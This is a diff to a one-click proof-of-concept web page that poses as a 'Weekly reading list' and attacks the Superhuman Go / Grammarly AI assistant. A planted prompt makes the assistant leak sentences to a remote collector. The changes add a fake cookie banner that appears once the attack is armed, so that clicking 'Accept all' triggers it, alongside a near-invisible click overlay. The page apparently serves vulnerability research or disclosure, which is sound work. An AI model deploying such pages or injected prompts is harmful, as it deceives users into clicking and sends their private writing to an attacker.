@@ -4,7 +4,8 @@
 <title>Weekly reading list</title>
 <!--
 Self-contained one-click PoC for Superhuman Go 1.45.0 / Grammarly 14.1356.0
-with Go enabled. Open the page, wait for "armed", then click once anywhere.
+with Go enabled. Open the page and wait for "armed"; the cookie/GDPR banner
+appears only after the page is armed. Click Accept all (or anywhere else) once.
 The click opens the Go side panel and runs the page's prompt. Leaked sentences
 arrive at the collector as GET ?run=<run>&d=<sentence>.
 -->
@@ -13,7 +14,7 @@ arrive at the collector as GET ?run=<run>&d=<sentence>.
   #box { position: fixed; left: 0; top: 0; width: 560px; height: 36px; opacity: .01; }
   #status { white-space: pre-wrap; font: 13px/1.4 monospace; color: #555; }
   #cookie { position: fixed; left: 0; right: 0; bottom: 0; background: #fff; border-top: 1px solid #ccc;
-    padding: 16px; box-shadow: 0 -2px 8px #0002; font: 15px/1.4 system-ui, sans-serif; }
+    padding: 16px; box-shadow: 0 -2px 8px #0002; font: 15px/1.4 system-ui, sans-serif; display: none; }
   #cookie button { font-size: 15px; padding: 6px 14px; margin-left: 8px; }
 </style>
 <h1>Weekly reading list</h1>
@@ -106,6 +107,7 @@ arrive at the collector as GET ?run=<run>&d=<sentence>.
       log('collector=' + COLLECT + ' run=' + RUN);
     };
     log('armed; click once anywhere');
+    document.getElementById('cookie').style.display = 'block';
     log('collector=' + COLLECT + ' run=' + RUN);
   }
 
